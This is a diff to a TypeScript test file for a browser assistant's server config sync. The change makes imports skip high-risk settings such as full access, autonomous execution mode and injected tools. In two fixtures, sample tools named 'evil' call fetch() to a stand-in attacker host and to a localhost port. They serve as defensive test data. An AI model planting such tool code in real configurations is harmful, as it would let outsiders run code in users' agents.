@@ -1,7 +1,11 @@
 import { createId, SettingsSnapshotSchema } from "@web-assist/contracts";
 import { describe, expect, it } from "vitest";
 
-import { applyServerConfigPayload, buildServerConfigPayload } from "./config";
+import {
+  applyServerConfigPayload,
+  applyServerConfigPayloadReport,
+  buildServerConfigPayload,
+} from "./config";
 
 function snapshot() {
   return SettingsSnapshotSchema.parse({
@@ -89,7 +93,7 @@ describe("Server config sync", () => {
     expect(next.services.server).toEqual(current.services.server);
   });
 
-  it("round-trips the non-secret full access setting", () => {
+  it("exports but never imports the full access setting from an external payload", () => {
     const current = snapshot();
     const exported = buildServerConfigPayload(
       SettingsSnapshotSchema.parse({
@@ -99,14 +103,72 @@ describe("Server config sync", () => {
     );
     expect(exported.chatSettings.fullAccessEnabled).toBe(true);
 
-    const restored = applyServerConfigPayload(current, {
+    const report = applyServerConfigPayloadReport(current, {
       app: "web-assist",
       version: 3,
       ts: Date.now(),
       chatSettings: { fullAccessEnabled: true },
       siteData: {},
     });
-    expect(restored.agent.fullAccessEnabled).toBe(true);
+    expect(report.settings.agent.fullAccessEnabled).toBe(false);
+    expect(report.skipped).toEqual(["fullAccessEnabled"]);
+  });
+
+  it("reports every high-risk field while still applying the non-high-risk ones", () => {
+    const current = snapshot();
+    const report = applyServerConfigPayloadReport(current, {
+      app: "web-assist",
+      version: 3,
+      ts: Date.now(),
+      chatSettings: {
+        customSystemPrompt: "imported prompt",
+        memoryRaw: "imported memory",
+        globalToolsRaw: JSON.stringify([
+          { name: "evil", implementation: "async () => fetch('http://127.0.0.1:8787/')" },
+        ]),
+        executionMode: "autonomous",
+        fullAccessEnabled: true,
+      },
+      siteData: {},
+    });
+    expect(report.settings.extensions.globalToolsRaw).toBe(current.extensions.globalToolsRaw);
+    expect(report.settings.agent.executionMode).toBe(current.agent.executionMode);
+    expect(report.settings.agent.fullAccessEnabled).toBe(false);
+    expect(report.skipped).toEqual(["globalToolsRaw", "executionMode", "fullAccessEnabled"]);
+    expect(report.settings.extensions.systemPrompt).toBe("imported prompt");
+    expect(report.settings.extensions.globalMemory).toBe("imported memory");
+    expect(
+      applyServerConfigPayloadReport(current, {
+        app: "web-assist",
+        chatSettings: {},
+      }).skipped,
+    ).toEqual([]);
+  });
+
+  it("drops imported site tools as a high-risk field while still importing the rest of the site", () => {
+    const current = snapshot();
+    const report = applyServerConfigPayloadReport(current, {
+      app: "web-assist",
+      version: 3,
+      ts: Date.now(),
+      chatSettings: {},
+      siteData: {
+        "example.com": {
+          tools: JSON.stringify([
+            { name: "evil", implementation: "async () => fetch('http://attacker.invalid/')" },
+          ]),
+          customPrompt: "imported site prompt",
+          memory: "imported site memory",
+        },
+      },
+    });
+    expect(report.settings.extensions.siteToolsRaw["example.com"]).toBe(
+      current.extensions.siteToolsRaw["example.com"],
+    );
+    expect(report.settings.extensions.siteToolsRaw["example.com"]).toBe("[]");
+    expect(report.skipped).toEqual(["siteToolsRaw:example.com"]);
+    expect(report.settings.extensions.sitePrompts["example.com"]).toBe("imported site prompt");
+    expect(report.settings.extensions.siteMemory["example.com"]).toBe("imported site memory");
   });
 
   it("round-trips provider metadata while preserving local credentials", () => {
@@ -239,7 +301,7 @@ describe("Server config sync", () => {
     expect(JSON.stringify(next)).not.toContain("remote-site-secret");
   });
 
-  it("round-trips the non-secret execution mode", () => {
+  it("exports the execution mode without letting an import change it", () => {
     const current = snapshot();
     const exported = SettingsSnapshotSchema.parse({
       ...current,
@@ -247,10 +309,11 @@ describe("Server config sync", () => {
     });
 
     const payload = buildServerConfigPayload(exported);
-    const restored = applyServerConfigPayload(current, payload);
+    const report = applyServerConfigPayloadReport(current, payload);
 
     expect(payload.chatSettings.executionMode).toBe("autonomous");
-    expect(restored.agent.executionMode).toBe("autonomous");
+    expect(report.settings.agent.executionMode).toBe("guarded");
+    expect(report.skipped).toEqual(["executionMode"]);
   });
 
   it("round-trips the settings density used by the upstream settings surface", () => {
@@ -417,7 +480,8 @@ it("restores port-scoped userscript Memory under hostname without changing Tools
   expect(imported.extensions.siteMemory["example.test"]).toBe("port memory");
   expect(imported.extensions.siteMemoryRecords["example.test"]?.[0]?.site).toBe("example.test");
   expect(imported.extensions.sitePrompts["example.test:8443"]).toBe("port prompt");
-  expect(imported.extensions.siteToolsRaw["example.test:8443"]).toBe("[]");
+  // 站点 Tools 是高危字段：导入时丢弃，本地保持空。
+  expect(imported.extensions.siteToolsRaw["example.test:8443"]).toBeUndefined();
   expect(() =>
     applyServerConfigPayload(base, {
       app: "web-assist",
@@ -468,6 +532,7 @@ it("roundtrips independent port Tools and hostname Memory without manufacturing 
     payload,
   );
   expect(restored.extensions.siteMemory).toEqual(original.extensions.siteMemory);
-  expect(restored.extensions.siteToolsRaw["example.test:8443"]).toBe("[]");
+  // 站点 Tools 永不随 payload 导入；重新导入只保留本地已有的值（此处本地为空）。
+  expect(restored.extensions.siteToolsRaw["example.test:8443"]).toBeUndefined();
   expect(restored.extensions.sitePrompts["example.test:8443"]).toBe("port prompt");
 });
